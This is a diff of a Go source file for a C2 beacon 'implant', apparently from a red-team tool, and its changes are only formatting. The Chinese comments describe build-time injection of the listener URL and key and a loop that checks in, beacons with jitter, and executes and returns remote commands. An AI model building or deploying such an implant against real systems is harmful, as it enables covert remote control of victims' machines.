@@ -1,15 +1,16 @@
 // Implant — 由 C2 listener 生成的 beacon 二进制。
 //
 // 构建时通过 -ldflags -X 注入：
-//   main.endpoint   listener URL（如 http://127.0.0.1:8443）
-//   main.keyHex     32 字节 master key 的 hex（与 listener 相同）
-//   main.pairCode   checkin 配对码
-//   main.listenerID listener 数字 id
+//
+//	main.endpoint   listener URL（如 http://127.0.0.1:8443）
+//	main.keyHex     32 字节 master key 的 hex（与 listener 相同）
+//	main.pairCode   checkin 配对码
+//	main.listenerID listener 数字 id
 //
 // 运行流程：
-//   1. checkin → 拿到 beacon_id + token；
-//   2. 循环：按 sleep+jitter 休眠 → beat（心跳 + 拉任务）→ 逐个执行命令 → result 回传；
-//   3. 收到 killed/连续失败时退出。
+//  1. checkin → 拿到 beacon_id + token；
+//  2. 循环：按 sleep+jitter 休眠 → beat（心跳 + 拉任务）→ 逐个执行命令 → result 回传；
+//  3. 收到 killed/连续失败时退出。
 //
 // 只依赖标准库 + internal/c2，交叉编译到 windows/linux/darwin × amd64/arm64。
 // 这是授权隔离靶场内的 C2 组件，由操作者自行负责使用边界。
@@ -63,8 +64,8 @@ func main() {
 	}
 	key, _ := c2.DeriveKey(master, "c2-channel")
 	s := &session{
-		key: key,
-		client: &http.Client{Timeout: 30 * time.Second},
+		key:     key,
+		client:  &http.Client{Timeout: 30 * time.Second},
 		profile: c2.Profile{SleepMs: 5000, JitterMinMs: 1000, JitterMaxMs: 3000},
 	}
 	if err := s.checkin(); err != nil {
